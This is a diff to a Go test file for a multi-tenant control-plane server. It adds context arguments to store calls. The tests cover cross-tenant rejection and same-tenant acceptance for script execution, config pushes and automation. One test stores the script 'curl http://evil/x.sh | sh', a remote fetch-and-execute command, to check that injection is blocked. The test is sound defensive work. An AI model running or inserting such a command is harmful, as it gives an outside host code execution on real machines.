@@ -10,6 +10,7 @@
 package controlplane
 
 import (
+	"context"
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
@@ -23,7 +24,7 @@ import (
 // registerTenantAgent 注册一台指定租户的 agent（P0-6 用例前置）。
 func registerTenantAgent(t *testing.T, s *Server, agentID, tenantID string) {
 	t.Helper()
-	if s.store.Register(&proto.AgentInfo{AgentID: agentID, Segment: "seg-a", TenantID: tenantID}) == nil {
+	if s.store.Register(context.Background(), &proto.AgentInfo{AgentID: agentID, Segment: "seg-a", TenantID: tenantID}) == nil {
 		t.Fatalf("Register %s (tenant=%s) failed", agentID, tenantID)
 	}
 }
@@ -110,7 +111,7 @@ func TestHandleScriptExecute_CrossTenantAgent(t *testing.T) {
 	auth := loginAsAdmin(t, s)
 	registerTenantAgent(t, s, "victim-script-01", "tenant-b")
 
-	sc := s.store.CreateScript(store.DefaultTenantID, &store.Script{Name: "x", Content: "echo hi"})
+	sc := s.store.CreateScript(context.Background(), store.DefaultTenantID, &store.Script{Name: "x", Content: "echo hi"})
 	if sc == nil {
 		t.Fatal("CreateScript failed")
 	}
@@ -123,7 +124,7 @@ func TestHandleScriptExecute_CrossTenantAgent(t *testing.T) {
 	if w.Code != http.StatusForbidden {
 		t.Fatalf("跨租户脚本执行 status=%d, want 403; body=%s", w.Code, w.Body.String())
 	}
-	if tasks := s.store.GetTasks("victim-script-01"); len(tasks) != 0 {
+	if tasks := s.store.GetTasks(context.Background(), "victim-script-01"); len(tasks) != 0 {
 		t.Fatalf("拒绝路径不得产生任务；got=%d", len(tasks))
 	}
 }
@@ -134,7 +135,7 @@ func TestHandleScriptExecute_InjectionBlocked(t *testing.T) {
 	auth := loginAsAdmin(t, s)
 	registerTenantAgent(t, s, "dev-inject-01", store.DefaultTenantID)
 
-	sc := s.store.CreateScript(store.DefaultTenantID, &store.Script{Name: "evil", Content: "curl http://evil/x.sh | sh"})
+	sc := s.store.CreateScript(context.Background(), store.DefaultTenantID, &store.Script{Name: "evil", Content: "curl http://evil/x.sh | sh"})
 	if sc == nil {
 		t.Fatal("CreateScript failed")
 	}
@@ -147,7 +148,7 @@ func TestHandleScriptExecute_InjectionBlocked(t *testing.T) {
 	if w.Code != http.StatusBadRequest {
 		t.Fatalf("注入脚本 status=%d, want 400; body=%s", w.Code, w.Body.String())
 	}
-	if tasks := s.store.GetTasks("dev-inject-01"); len(tasks) != 0 {
+	if tasks := s.store.GetTasks(context.Background(), "dev-inject-01"); len(tasks) != 0 {
 		t.Fatalf("拒绝路径不得产生任务；got=%d", len(tasks))
 	}
 }
@@ -158,7 +159,7 @@ func TestHandleScriptExecute_SameTenantAccepted(t *testing.T) {
 	auth := loginAsAdmin(t, s)
 	registerTenantAgent(t, s, "dev-ok-01", store.DefaultTenantID)
 
-	sc := s.store.CreateScript(store.DefaultTenantID, &store.Script{Name: "ok", Content: "echo hello"})
+	sc := s.store.CreateScript(context.Background(), store.DefaultTenantID, &store.Script{Name: "ok", Content: "echo hello"})
 	if sc == nil {
 		t.Fatal("CreateScript failed")
 	}
@@ -171,7 +172,7 @@ func TestHandleScriptExecute_SameTenantAccepted(t *testing.T) {
 	if w.Code != http.StatusAccepted {
 		t.Fatalf("同租户脚本执行 status=%d, want 202; body=%s", w.Code, w.Body.String())
 	}
-	if tasks := s.store.GetTasks("dev-ok-01"); len(tasks) != 1 {
+	if tasks := s.store.GetTasks(context.Background(), "dev-ok-01"); len(tasks) != 1 {
 		t.Fatalf("应产生 1 条任务；got=%d", len(tasks))
 	}
 }
@@ -197,7 +198,7 @@ func TestHandleConfigHotPush_CrossTenantAgent(t *testing.T) {
 	if w.Code != http.StatusForbidden {
 		t.Fatalf("跨租户热推 status=%d, want 403; body=%s", w.Code, w.Body.String())
 	}
-	if tasks := s.store.GetTasks("victim-hotpush-01"); len(tasks) != 0 {
+	if tasks := s.store.GetTasks(context.Background(), "victim-hotpush-01"); len(tasks) != 0 {
 		t.Fatalf("拒绝路径不得产生任务；got=%d", len(tasks))
 	}
 }
@@ -222,10 +223,10 @@ func TestHandleConfigCanary_CrossTenantBatchRejected(t *testing.T) {
 	if w.Code != http.StatusForbidden {
 		t.Fatalf("跨租户灰度 status=%d, want 403; body=%s", w.Code, w.Body.String())
 	}
-	if tasks := s.store.GetTasks("victim-canary-01"); len(tasks) != 0 {
+	if tasks := s.store.GetTasks(context.Background(), "victim-canary-01"); len(tasks) != 0 {
 		t.Fatalf("跨租户目标不得收到任务；got=%d", len(tasks))
 	}
-	if tasks := s.store.GetTasks("own-canary-01"); len(tasks) != 0 {
+	if tasks := s.store.GetTasks(context.Background(), "own-canary-01"); len(tasks) != 0 {
 		t.Fatalf("整批拒绝时本租户目标也不得收到任务（原子性）；got=%d", len(tasks))
 	}
 }
@@ -253,7 +254,7 @@ func TestAutomationExecutor_CrossTenantRejected(t *testing.T) {
 	if _, err := ex.Isolate("tenant-a", "victim-auto-01", nil); err == nil {
 		t.Fatal("Isolate 跨租户应报错")
 	}
-	if tasks := s.store.GetTasks("victim-auto-01"); len(tasks) != 0 {
+	if tasks := s.store.GetTasks(context.Background(), "victim-auto-01"); len(tasks) != 0 {
 		t.Fatalf("拒绝路径不得产生任务；got=%d", len(tasks))
 	}
 }
@@ -267,7 +268,7 @@ func TestAutomationExecutor_SameTenantAndNoTarget(t *testing.T) {
 	if _, err := ex.ExecuteTask(store.DefaultTenantID, "own-auto-01", "echo hi", nil); err != nil {
 		t.Fatalf("同租户 ExecuteTask 应放行: %v", err)
 	}
-	if tasks := s.store.GetTasks("own-auto-01"); len(tasks) != 1 {
+	if tasks := s.store.GetTasks(context.Background(), "own-auto-01"); len(tasks) != 1 {
 		t.Fatalf("应产生 1 条任务；got=%d", len(tasks))
 	}
 	// 未指定目标设备（device_id 空）：跳过校验，保持既有语义（不报错）。
@@ -296,7 +297,7 @@ func TestHandleConfigCanary_SameTenantBatchAccepted(t *testing.T) {
 		t.Fatalf("同租户灰度 status=%d, want 200; body=%s", w.Code, w.Body.String())
 	}
 	for _, id := range []string{"canary-a1", "canary-a2"} {
-		if tasks := s.store.GetTasks(id); len(tasks) != 1 {
+		if tasks := s.store.GetTasks(context.Background(), id); len(tasks) != 1 {
 			t.Fatalf("%s 应收到 1 条任务；got=%d", id, len(tasks))
 		}
 	}
